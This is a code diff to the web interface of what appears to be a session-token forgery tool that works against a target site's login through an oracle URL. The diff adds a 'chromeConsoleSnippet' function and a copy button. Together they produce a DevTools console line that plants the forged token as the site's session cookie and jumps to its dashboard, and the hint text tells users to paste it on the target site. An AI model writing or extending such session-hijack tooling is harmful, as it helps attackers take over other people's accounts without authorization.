@@ -107,7 +107,8 @@
     if (!force && verifyTouched) return;
     try {
       const url = new URL($("oracle-url").value.trim());
-      $("verify-url").value = `${url.origin}/dashboard`;
+      const base = url.pathname.replace(/\/[^/]*$/, "");
+      $("verify-url").value = `${url.origin}${base}/dashboard`;
     } catch {
       /* the user is still typing */
     }
@@ -345,6 +346,39 @@
     return wrapper;
   }
 
+  function snippetRow(snippet, hint) {
+    const wrapper = el("div");
+    wrapper.append(el("p", "muted small", hint));
+    const row = el("div", "token-row");
+    const code = el("code", "console-snippet", snippet);
+    const button = el("button", "btn tiny secondary", "Copy");
+    button.type = "button";
+    button.addEventListener("click", async () => {
+      try {
+        await navigator.clipboard.writeText(snippet);
+        button.textContent = "Copied";
+      } catch {
+        button.textContent = "Select manually";
+      }
+      setTimeout(() => {
+        button.textContent = "Copy";
+      }, 1400);
+    });
+    row.append(code, button);
+    wrapper.append(row);
+    return wrapper;
+  }
+
+  function chromeConsoleSnippet(result) {
+    const cookieName = result.cookie_name || "vault_session";
+    const verifyUrl = result.verify_url || "/dashboard";
+    const secure = String(verifyUrl).startsWith("https://") ? "; Secure" : "";
+    return (
+      `document.cookie = "${cookieName}=${result.forged_token}; path=/${secure}; SameSite=Lax";\n` +
+      `location.href = "${verifyUrl}";`
+    );
+  }
+
   function renderResult(job) {
     const result = job.result;
     const card = $("result-card");
@@ -396,6 +430,12 @@
       tokenRow(
         result.forged_token,
         `Forged token — send it as Cookie: ${result.cookie_name}=<token>`,
+      ),
+    );
+    body.append(
+      snippetRow(
+        chromeConsoleSnippet(result),
+        "Test it in Chrome: open the target site, press F12 → Console, paste this, then press Enter:",
       ),
     );
     body.append(evidenceList(result.evidence));
